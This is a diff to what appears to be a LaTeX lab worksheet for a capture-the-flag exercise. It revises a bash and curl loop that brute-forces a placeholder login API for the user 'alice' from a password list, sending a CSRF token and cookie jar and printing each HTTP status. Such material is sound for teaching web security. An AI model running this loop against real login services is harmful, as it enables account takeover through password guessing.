@@ -252,23 +252,25 @@ JSON content type, and \cmd{--data} is the login body. A wrong password such as
 
 \subsection*{Automate it over the list}
 
-Rather than editing the password by hand each time, loop over every line of the
-candidate file and stop at the first \cmd{200}:
+Make sure you ran the token step above \textbf{in this same terminal} first, so
+\cmd{\$tok} is set --- otherwise every attempt comes back \cmd{403}. Then loop over
+every line of the candidate file. Let \cmd{curl} print the status \emph{and} the
+password in one line (with \cmd{-w}), so there is no separate \cmd{echo} to get
+tangled up:
 
 \begin{shbox}
 while read -r pw; do
-  code=$(curl -s -o /dev/null -w '%{http_code}' -b jar \
-         -X POST http://<target-ip>:<port>/support/api/login \
-         -H "X-CSRF-Token: $tok" -H 'Content-Type: application/json' \
-         --data "{\"name\":\"alice\",\"password\":\"$pw\"}")
-  echo "$code  $pw"
-  [ "$code" = 200 ] && { echo "==> found: $pw"; break; }
+  curl -s -o /dev/null -w "%{http_code}  $pw\n" -b jar \
+    -X POST http://<target-ip>:<port>/support/api/login \
+    -H "X-CSRF-Token: $tok" -H 'Content-Type: application/json' \
+    --data "{\"name\":\"alice\",\"password\":\"$pw\"}"
 done < ~/Desktop/attacks/candidate-passwords.txt
 \end{shbox}
 
-Run it. Every wrong candidate prints \cmd{401}; the one that prints \cmd{200} is
-\cmd{alice}'s password --- and that value is your flag. The sheet does not give it
-to you; you read it off your own run.
+Run it. You get one line per candidate --- its HTTP status, then the password tried.
+Every wrong one shows \cmd{401}; the line that shows \cmd{200} is \cmd{alice}'s
+password, and that value is your flag. (The sheet does not give it to you; you read
+it off your own run.)
 
 \figplaceholder{Your own loop trying the candidates and stopping on HTTP 200.}
 \figcap{3}{alice's password recovered with your own online dictionary attack.}
